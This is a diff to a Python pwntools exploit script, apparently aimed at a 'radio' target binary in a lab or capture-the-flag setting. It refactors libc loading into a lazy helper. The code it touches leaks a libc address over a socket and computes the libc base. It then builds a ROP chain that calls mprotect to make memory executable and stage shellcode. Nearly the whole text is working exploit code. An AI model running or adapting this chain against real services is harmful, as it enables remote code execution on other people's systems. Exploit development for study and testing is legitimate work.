@@ -15,7 +15,14 @@ except Exception:
 from pwn import context, ELF, p64
 
 context.log_level = "error"; context.arch = "amd64"
-LIBC = ELF(os.environ.get("V4_LIBC", "/tmp/radio_targets/libc_v4.so.6"), checksec=False)
+_libc_obj = None
+
+
+def _libc():
+    global _libc_obj
+    if _libc_obj is None:
+        _libc_obj = ELF(os.environ.get("V4_LIBC") or radio.ensure_libc(4), checksec=False)
+    return _libc_obj
 
 OFF_DEFAULT_ACTIVE = 0xa2f30
 REV_MASK           = 0x9E3779B97F4A7C15
@@ -111,11 +118,11 @@ class V4:
         data = _recvn(s, 16); s.close()
         if len(data) < 8:
             raise RuntimeError("leak failed (%d)" % len(data))
-        self.libc = struct.unpack("<Q", data[:8])[0] - LIBC.symbols["write"]
+        self.libc = struct.unpack("<Q", data[:8])[0] - _libc().symbols["write"]
         return self.libc
 
     def stage_shellcode(self, shellcode):
-        E = self.base; mprotect = self.libc + LIBC.symbols["mprotect"]
+        E = self.base; mprotect = self.libc + _libc().symbols["mprotect"]
         c = p64(E + POP_RDI_RBP) + p64(E + MPROTECT_PAGE) + p64(0)
         c += p64(E + POP_RSI) + p64(0x1000)
         c += self._set_rdx(E, 7) + p64(mprotect)
